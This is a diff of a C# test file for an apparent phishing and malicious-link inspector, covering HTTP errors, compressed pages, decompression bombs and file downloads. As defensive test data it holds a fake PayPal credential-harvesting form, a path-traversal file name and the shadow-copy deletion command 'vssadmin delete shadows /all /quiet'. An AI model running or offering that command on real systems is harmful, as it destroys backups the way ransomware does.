@@ -1,3 +1,4 @@
+using System.IO.Compression;
 using System.Net;
 using System.Net.Sockets;
 using NineLives.Core.Models;
@@ -122,7 +123,7 @@ public sealed class PhishingInspectorTests
     [InlineData("<title>Intranet</title><form action='/session'><input type=password>", ThreatVerdict.Benign, "The page asks for a password.")]
     [InlineData("<title>Microsoft results beat expectations</title><p>News</p>", ThreatVerdict.Benign, "The page is titled")]
     [InlineData("<title>Excel tips from Microsoft fans</title><input type=password>", ThreatVerdict.Benign, "names 'microsoft' in its title")]
-    [InlineData("<title>Docs</title><p>Run <code>powershell Get-Date</code></p><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
+    [InlineData("<title>Docs</title><p>Run <code>powershell Get-Date</code> to see the time of your computer in the format of your country.</p><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
     public async Task Page_IsJudgedByWhatItDoesToItsVisitor(string html, ThreatVerdict expected, string finding)
     {
         // A hacked site, whose address gives nothing away
@@ -162,8 +163,117 @@ public sealed class PhishingInspectorTests
         var binary = await InspectAsync("https://a.example.org/", _ => new HttpResponseMessage { Content = new ByteArrayContent([0, 1, 2]) { Headers = { ContentType = new("application/pdf") } } });
 
         Assert.All([huge, broken], r => Assert.Contains(r.Findings, f => f.Contains("asks for a password")));
-        Assert.Empty(binary.Findings);
+        Assert.All([huge, broken], r => Assert.Contains(r.Findings, AnalysisGap.IsIn));
+        Assert.Contains(binary.Findings, f => f.StartsWith("The link downloads"));
         Assert.All([huge, broken, binary], r => Assert.Equal(200, r.HttpStatusCode));
+    }
+
+    /// <summary>The site decides what it sends to whom, so an answer without a page says nothing about the site.</summary>
+    [Theory]
+    [InlineData(HttpStatusCode.Forbidden, "<title>Just a moment...</title>", "HTTP 403")]
+    [InlineData(HttpStatusCode.NotFound, "Not found", "HTTP 404")]
+    [InlineData(HttpStatusCode.OK, "", "empty page")]
+    public async Task AnswerWithoutThePage_IsNotCalledBenign(HttpStatusCode status, string body, string reason)
+    {
+        var result = await InspectAsync("https://quiet.example.org/", _ =>
+        {
+            var response = Html(body);
+            response.StatusCode = status;
+            return response;
+        });
+
+        Assert.Equal(ThreatVerdict.Unknown, result.Verdict);
+        Assert.Contains(result.Findings, f => f.Contains(reason) && AnalysisGap.IsIn(f));
+    }
+
+    [Theory]
+    [InlineData("gzip")]
+    [InlineData("br")]
+    [InlineData("deflate")]
+    [InlineData("deflate, gzip")]
+    public async Task CompressedPage_IsReadLikeABrowserReadsIt(string encoding)
+    {
+        var result = await InspectAsync("https://gardening-club.example.org/spring/", request =>
+        {
+            Assert.Equal("gzip, deflate, br", request.Headers.AcceptEncoding.ToString());
+            return Compressed(encoding, "<title>PayPal login</title><form action='https://harvest.example.net/p'><input type=password></form>");
+        });
+
+        Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
+    }
+
+    [Fact]
+    public async Task CompressedPage_ThatCannotBeRead_IsNotCalledBenign()
+    {
+        var unknown = await InspectAsync("https://a.example.org/", _ => Compressed("zstd", "x"));
+        var broken = await InspectAsync("https://a.example.org/", _ =>
+        {
+            var response = Html("not compressed at all");
+            response.Content.Headers.ContentEncoding.Add("gzip");
+            return response;
+        });
+        var bomb = await InspectAsync("https://a.example.org/", _ => Compressed("gzip", new string(' ', 60_000_000)));
+
+        Assert.All([unknown, broken, bomb], r => Assert.Equal(ThreatVerdict.Unknown, r.Verdict));
+        Assert.Contains(unknown.Findings, f => f.Contains("unknown way (zstd)"));
+        Assert.Contains(bomb.Findings, f => f.Contains("Only the first 4 MB"));
+    }
+
+    [Fact]
+    public async Task LinkToAFile_IsJudgedByTheFile()
+    {
+        static HttpResponseMessage File(byte[] content, string? type, string? name)
+        {
+            var response = new HttpResponseMessage { Content = new ByteArrayContent(content) };
+            response.Content.Headers.ContentType = type is null ? null : new(type);
+            response.Content.Headers.ContentDisposition = name is null ? null : new("attachment") { FileName = name };
+            return response;
+        }
+
+        var script = "vssadmin delete shadows /all /quiet"u8.ToArray();
+        var named = await InspectAsync("https://files.example.org/get?id=1", _ => File(script, "text/html", "..\\..\\run.ps1"));
+        var typed = await InspectAsync("https://files.example.org/a/run.ps1", _ => File(script, "application/octet-stream", null));
+        var large = await InspectAsync("https://files.example.org/big.iso", _ => File(new byte[11_000_000], "application/octet-stream", null));
+        var harmless = await InspectAsync("https://files.example.org/notes.txt", _ => File("Meeting at ten."u8.ToArray(), "application/octet-stream", null));
+        var picture = await InspectAsync("https://files.example.org/a.png", _ => File([1, 2, 3], "image/png", null));
+
+        Assert.All([named, typed], r =>
+        {
+            Assert.Equal(ThreatVerdict.Suspicious, r.Verdict);
+            Assert.Equal(("run.ps1", ThreatVerdict.Suspicious), (r.Download!.FileName, r.Download.Verdict));
+            Assert.Equal(r.OriginalUrl, r.Download.ContainedIn);
+        });
+        Assert.Equal((ThreatVerdict.Unknown, null), (large.Verdict, large.Download));
+        Assert.Equal((ThreatVerdict.Benign, "notes.txt"), (harmless.Verdict, harmless.Download!.FileName));
+        Assert.Equal((ThreatVerdict.Benign, null), (picture.Verdict, picture.Download));
+    }
+
+    private static HttpResponseMessage Compressed(string encodings, string html)
+    {
+        var content = System.Text.Encoding.UTF8.GetBytes(html);
+        foreach (var encoding in encodings.Split(", "))
+        {
+            using var output = new MemoryStream();
+            using (Stream compressor = encoding switch
+            {
+                "gzip" => new GZipStream(output, CompressionLevel.Fastest),
+                "br" => new BrotliStream(output, CompressionLevel.Fastest),
+                _ => new ZLibStream(output, CompressionLevel.Fastest)
+            })
+            {
+                compressor.Write(content);
+            }
+
+            content = output.ToArray();
+        }
+
+        var response = new HttpResponseMessage { Content = new ByteArrayContent(content) { Headers = { ContentType = new("text/html") } } };
+        foreach (var encoding in encodings.Split(", "))
+        {
+            response.Content.Headers.ContentEncoding.Add(encoding);
+        }
+
+        return response;
     }
 
     [Theory]
@@ -233,7 +343,7 @@ public sealed class PhishingInspectorTests
         Func<string, IPAddress[]>? resolve = null)
     {
         var guard = new SsrfGuard((host, _) => Task.FromResult((resolve ?? (_ => [IPAddress.Parse("93.184.216.34")]))(host)));
-        return new PhishingInspector(guard, (_, _) => new Handler(respond ?? (_ => new HttpResponseMessage(HttpStatusCode.OK)))).InspectAsync(url);
+        return new PhishingInspector(guard, (_, _) => new Handler(respond ?? (_ => Html("<title>Spring</title><p>Our garden opens in March.</p>"))), new StaticArtifactAnalyzer(new IocExtractor())).InspectAsync(url);
     }
 
     private sealed class Handler(Func<HttpRequestMessage, HttpResponseMessage> respond) : HttpMessageHandler
